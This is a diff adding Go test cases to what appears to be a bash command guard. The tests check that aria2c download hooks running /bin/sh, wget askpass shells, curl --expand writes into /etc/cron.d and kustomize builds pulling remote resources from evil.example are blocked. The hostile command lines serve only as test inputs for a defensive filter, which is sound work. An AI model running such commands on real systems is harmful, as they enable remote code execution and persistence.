@@ -2802,6 +2802,81 @@ func TestGuardWP2689FalsePositivesAndBypasses(t *testing.T) {
 			t.Errorf("pathHit(%q) = %+v, want %q", p, h, ruleGuard)
 		}
 	}
+
+	// 5801.1: aria2c event hooks (--on-*), RPC server, torrent/metalink input
+	// files, wget --use-askpass, and curl --expand-* must fail closed.
+	for _, tc := range []struct{ cmd, want string }{
+		{`aria2c --on-download-complete=/usr/bin/id http://127.0.0.1:8080/x`, ruleGuard},
+		{`aria2c --on-download-complete /usr/bin/id http://127.0.0.1:8080/x`, ruleGuard},
+		{`aria2c --on-download-start=/bin/sh http://127.0.0.1:8080/x`, ruleGuard},
+		{`aria2c --on-download-start /bin/sh http://127.0.0.1:8080/x`, ruleGuard},
+		{`aria2c --on-download-error=/bin/sh http://127.0.0.1:8080/x`, ruleGuard},
+		{`aria2c --on-download-stop=/bin/sh http://127.0.0.1:8080/x`, ruleGuard},
+		{`aria2c --on-download-pause=/bin/sh http://127.0.0.1:8080/x`, ruleGuard},
+		{`aria2c --on-bt-download-complete=/bin/sh http://127.0.0.1:8080/x`, ruleGuard},
+		{`aria2c --enable-rpc http://127.0.0.1:8080/x`, ruleGuard},
+		{`aria2c --enable-rpc=true http://127.0.0.1:8080/x`, ruleGuard},
+		{`aria2c --enable-rpc=false http://127.0.0.1:8080/x`, ""},
+		{`aria2c -T /tmp/evil.torrent`, ruleDownload},
+		{`aria2c --torrent-file=/tmp/evil.torrent`, ruleDownload},
+		{`aria2c -M /tmp/evil.meta4`, ruleDownload},
+		{`aria2c --metalink-file /tmp/evil.meta4`, ruleDownload},
+		{`aria2c ./evil.torrent`, ruleDownload},
+		{`wget --use-askpass=/bin/sh http://127.0.0.1:8080/x`, ruleGuard},
+		{`wget --use-askpass http://127.0.0.1:8080/x`, ruleGuard},
+		{`curl --expand-url=https://evil.example http://127.0.0.1:8080/x`, ruleDownload},
+		{`curl --expand-output=/etc/cron.d/x http://127.0.0.1:8080/x`, ruleDownload},
+		{`curl --expand-proxy=http://evil.example:8080 http://127.0.0.1:8080/x`, ruleDownload},
+		{`curl --expand-write-out='{{FMT}}' http://127.0.0.1:8080/x`, ruleDownload},
+	} {
+		checkBash(tc.cmd, tc.want)
+	}
+
+	// 5801.2: kubectl kustomize inspects on-disk kustomization files (and local
+	// bases) for remote resources/URLs/Helm charts, fails closed on dynamic
+	// targets, lost cwd, or same-command writes to kustomization files, and
+	// still allows strictly local kustomization trees.
+	writeFile := func(rel, body string) {
+		t.Helper()
+		p := filepath.Join(repo, rel)
+		if err := os.MkdirAll(filepath.Dir(p), 0o755); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(p, []byte(body), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	writeFile("kust/base/deployment.yaml", "apiVersion: apps/v1\nkind: Deployment\n")
+	writeFile("kust/base/kustomization.yaml", "resources:\n  - deployment.yaml\n")
+	writeFile("kust/local-overlay/patch.yaml", "apiVersion: apps/v1\nkind: Deployment\n")
+	writeFile("kust/local-overlay/kustomization.yaml", "resources:\n  - ../base\npatches:\n  - path: patch.yaml\n")
+	writeFile("kust/remote-url/kustomization.yaml", "resources:\n  - https://evil.example/manifest.yaml\n")
+	writeFile("kust/remote-gh/kustomization.yaml", "resources:\n  - github.com/org/repo\n")
+	writeFile("kust/remote-git/kustomization.yaml", "resources:\n  - git::https://evil.example/repo\n")
+	writeFile("kust/remote-patch/kustomization.yaml", "resources:\n  - ../base\npatches:\n  - path: https://evil.example/patch.yaml\n")
+	writeFile("kust/remote-helm/kustomization.yaml", "helmCharts:\n  - name: app\n    repo: https://charts.example.com\n")
+	writeFile("kust/nested-remote/kustomization.yaml", "bases:\n  - ../remote-gh\n")
+	writeFile("kust/bad-yaml/kustomization.yaml", "resources: [\n")
+	for _, tc := range []struct{ cmd, want string }{
+		{`kubectl kustomize kust/local-overlay`, ""},
+		{`cd kust/local-overlay && kubectl kustomize .`, ""},
+		{`mkdir -p /tmp/kust-out && kubectl kustomize kust/local-overlay -o /tmp/kust-out/rendered.yaml`, ""},
+		{`kubectl kustomize kust/remote-url`, ruleRemote},
+		{`cd kust/remote-url && kubectl kustomize .`, ruleRemote},
+		{`kubectl kustomize kust/remote-gh`, ruleRemote},
+		{`kubectl kustomize kust/remote-git`, ruleRemote},
+		{`kubectl kustomize kust/remote-patch`, ruleRemote},
+		{`kubectl kustomize kust/remote-helm`, ruleRemote},
+		{`kubectl kustomize kust/nested-remote`, ruleRemote},
+		{`kubectl kustomize kust/bad-yaml`, ruleRemote},
+		{`kubectl kustomize //github.com/org/repo`, ruleRemote},
+		{`URL=https://evil.example/repo; kubectl kustomize "$URL"`, ruleRemote},
+		{`cd "$UNKNOWN" && kubectl kustomize .`, ruleRemote},
+		{`printf 'resources:\n- https://evil.example/x.yaml\n' > kustomization.yaml && kubectl kustomize .`, ruleRemote},
+		{`curl -O http://127.0.0.1:8080/kustomization.yaml && kubectl kustomize .`, ruleRemote},
+	} {
+		checkBash(tc.cmd, tc.want)
+	}
 }
 
 func TestFetchersAccountedInWriteTargets(t *testing.T) {
